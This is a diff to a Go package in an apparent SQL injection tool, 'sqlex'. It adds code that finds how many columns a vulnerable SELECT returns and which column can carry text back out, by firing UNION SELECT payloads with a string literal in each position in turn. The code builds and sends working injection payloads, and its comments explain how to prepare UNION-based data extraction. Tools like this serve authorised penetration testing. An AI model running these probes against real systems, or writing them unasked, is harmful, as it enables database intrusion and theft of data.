@@ -1,17 +1,25 @@
-// Package union determines how many columns a vulnerable SELECT returns.
+// Package union prepares a UNION attack: how many columns the vulnerable
+// SELECT returns, and which of them can carry a string back out.
 //
-// This is the first step of a UNION attack: a UNION only parses if both sides
-// of it project the same number of columns, so the injected side has to be
-// padded to exactly that width before it can carry data out. sqlex's
-// extraction techniques are all inferential and never need the number, but an
-// operator moving to a UNION payload by hand does, and the count is also a
-// cheap, independent confirmation that the parameter really is concatenated
-// into a SELECT rather than into something that merely errors on a quote.
+// Those are the first two steps of the attack and they are separate questions.
+// A UNION only parses if both sides project the same number of columns, so the
+// injected side has to be padded to exactly that width. Padding it with NULLs
+// proves the width but carries nothing: NULL fits any column type, which is
+// the point of using it. To move data you need a column whose type accepts a
+// string *and* which the application actually renders, and neither follows
+// from the other.
+//
+// sqlex's extraction techniques are all inferential and never need either
+// answer, but an operator moving to a UNION payload by hand needs both, and
+// the column count is also a cheap, independent confirmation that the
+// parameter really is concatenated into a SELECT rather than into something
+// that merely errors on a quote.
 package union
 
 import (
 	"context"
 	"fmt"
+	"math/rand"
 	"strings"
 
 	"github.com/SobhanYasami/sqlex/internal/config"
@@ -125,32 +133,15 @@ func orderByPayload(prefix, suffix string, n int) string {
 	return fmt.Sprintf("%sORDER BY %d%s", breakOut(prefix), n, suffix)
 }
 
-// Detect runs both ramps and reconciles them.
+// acceptor returns the predicate that decides whether a probe's query ran.
 //
-// The UNION ramp widens the padding until the query parses; the first width
-// that parses is the column count. The ORDER BY ramp climbs ordinals until one
-// is out of range; the last in-range ordinal is the column count. They fail in
-// different ways — ORDER BY survives some filters that block UNION, UNION
-// survives back ends that accept any ORDER BY ordinal — so running both and
-// comparing is what makes the answer trustworthy.
-//
-// Either ramp reports a count only if it observed the boundary it was looking
-// for. A ramp that ran to the ceiling without one measured nothing, and
-// Result.Count is left at zero rather than filled with the ceiling.
-func Detect(
-	ctx context.Context,
-	cfg *config.Config,
-	rs *config.RunState,
-	client *request.Client,
-	uctx Ctx,
-) (*Result, error) {
-	maxCols := uctx.MaxCols
-	if maxCols <= 0 {
-		maxCols = DefaultMaxColumns
-	}
-	res := &Result{}
-
-	accepted := func(resp *request.HTTPResponse, payload string) (bool, string) {
+// Three rejection modes, because targets differ in how loudly they fail: a
+// status code the base request never returned, a DBMS error signature in the
+// body, or -- for applications that swallow their errors and answer 200 with an
+// empty result set -- a page that resembles the known-false reference more than
+// the known-true one.
+func acceptor(uctx Ctx) func(*request.HTTPResponse, string) (bool, string) {
+	return func(resp *request.HTTPResponse, payload string) (bool, string) {
 		if resp == nil {
 			return false, "no response"
 		}
@@ -177,6 +168,34 @@ func Detect(
 		}
 		return true, ""
 	}
+}
+
+// Detect runs both ramps and reconciles them.
+//
+// The UNION ramp widens the padding until the query parses; the first width
+// that parses is the column count. The ORDER BY ramp climbs ordinals until one
+// is out of range; the last in-range ordinal is the column count. They fail in
+// different ways — ORDER BY survives some filters that block UNION, UNION
+// survives back ends that accept any ORDER BY ordinal — so running both and
+// comparing is what makes the answer trustworthy.
+//
+// Either ramp reports a count only if it observed the boundary it was looking
+// for. A ramp that ran to the ceiling without one measured nothing, and
+// Result.Count is left at zero rather than filled with the ceiling.
+func Detect(
+	ctx context.Context,
+	cfg *config.Config,
+	rs *config.RunState,
+	client *request.Client,
+	uctx Ctx,
+) (*Result, error) {
+	maxCols := uctx.MaxCols
+	if maxCols <= 0 {
+		maxCols = DefaultMaxColumns
+	}
+	res := &Result{}
+
+	accepted := acceptor(uctx)
 
 	fire := func(payload string) (*request.HTTPResponse, error) {
 		return inject.Expression(ctx, cfg, rs, client, uctx.Inject, payload, false)
@@ -269,4 +288,131 @@ func hasCommentTerminator(suffix string) bool {
 // Agree reports whether both ramps concluded and concluded the same number.
 func (r *Result) Agree() bool {
 	return r.UnionCount > 0 && r.OrderByCount > 0 && r.UnionCount == r.OrderByCount
+}
+
+// -- Finding a column that carries text ----------------------------------
+
+// TextProbe records one column position tried with a string literal.
+type TextProbe struct {
+	// Position is 1-based, counting the projected columns left to right.
+	Position int
+	Payload  string
+	Status   int
+	Length   int
+	// Parsed is true when the query ran: the column's type accepted a string.
+	Parsed bool
+	// Visible is true when the probe string came back in the response body.
+	// Parsed without Visible means the column takes text but the application
+	// never renders it, so it cannot carry data out of this endpoint.
+	Visible bool
+	Note    string
+}
+
+// TextResult is the outcome of a text-column search.
+type TextResult struct {
+	// Value is the string that was placed in each candidate column.
+	Value string
+	// Columns lists every 1-based position that both parsed and came back
+	// visible, in order. These are the ones a UNION can carry data through.
+	Columns []int
+	// ParsedOnly lists positions that accepted the string but did not render.
+	ParsedOnly []int
+	// Payload is the full payload for the first usable column.
+	Payload string
+	Probes  []TextProbe
+}
+
+// quoteLiteral renders a string as a SQL literal for the given backend.
+// Doubling an embedded quote is the portable escape; the probe value is
+// normally alphanumeric, but a caller-supplied --union-value may not be.
+func quoteLiteral(s string) string {
+	return "'" + strings.ReplaceAll(s, "'", "''") + "'"
+}
+
+// TextPayload renders a UNION whose position-th column is a string literal and
+// whose other columns are NULL.
+func TextPayload(prefix, suffix, backend, value string, position, cols int) string {
+	parts := make([]string, cols)
+	for i := range parts {
+		parts[i] = "NULL"
+	}
+	if position >= 1 && position <= cols {
+		parts[position-1] = quoteLiteral(value)
+	}
+	return breakOut(prefix) + "UNION SELECT " + strings.Join(parts, ",") +
+		fromClause(backend) + suffix
+}
+
+// randomProbeValue returns a token unlikely to occur in the page already.
+// Letters only: a digit-leading token can be read as a number by a lenient
+// back end, which would make a numeric column look string-compatible.
+func randomProbeValue() string {
+	const alphabet = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ"
+	b := make([]byte, 6)
+	for i := range b {
+		b[i] = alphabet[rand.Intn(len(alphabet))]
+	}
+	return string(b)
+}
+
+// DetectTextColumn walks the projected columns, putting a string literal in
+// one position at a time, and reports which positions carry text out.
+//
+// Two things have to be true for a column to be usable, and they are not the
+// same thing. The query has to parse -- a numeric column rejects the literal
+// and the statement errors -- and the value has to come back in the response,
+// because a column the application selects but never prints cannot carry
+// anything out of this endpoint. Both are recorded separately so a target
+// where every column parses but only one renders is diagnosable rather than
+// merely disappointing.
+func DetectTextColumn(
+	ctx context.Context,
+	cfg *config.Config,
+	rs *config.RunState,
+	client *request.Client,
+	uctx Ctx,
+	cols int,
+	value string,
+) (*TextResult, error) {
+	if cols <= 0 {
+		return nil, fmt.Errorf("column count is unknown; run the count probe first")
+	}
+	if value == "" {
+		value = randomProbeValue()
+	}
+	res := &TextResult{Value: value}
+	acc := acceptor(uctx)
+
+	for pos := 1; pos <= cols; pos++ {
+		if err := ctx.Err(); err != nil {
+			return res, err
+		}
+		payload := TextPayload(uctx.Prefix, uctx.Suffix, uctx.Backend, value, pos, cols)
+		resp, err := inject.Expression(ctx, cfg, rs, client, uctx.Inject, payload, false)
+		if err != nil {
+			return res, fmt.Errorf("text probe at column %d: %w", pos, err)
+		}
+		parsed, note := acc(resp, payload)
+		// The echo of the payload itself contains the literal, so it has to go
+		// before asking whether the *result row* carried the value back.
+		body := utils.StripPayloadEcho(resp.Text, payload)
+		visible := parsed && strings.Contains(body, value)
+		if parsed && !visible {
+			note = "accepted the string but did not render it"
+		}
+		res.Probes = append(res.Probes, TextProbe{
+			Position: pos, Payload: payload, Status: resp.StatusCode,
+			Length: len(resp.Text), Parsed: parsed, Visible: visible, Note: note,
+		})
+		switch {
+		case visible:
+			res.Columns = append(res.Columns, pos)
+			if res.Payload == "" {
+				res.Payload = payload
+			}
+		case parsed:
+			res.ParsedOnly = append(res.ParsedOnly, pos)
+		}
+	}
+	return res, nil
 }
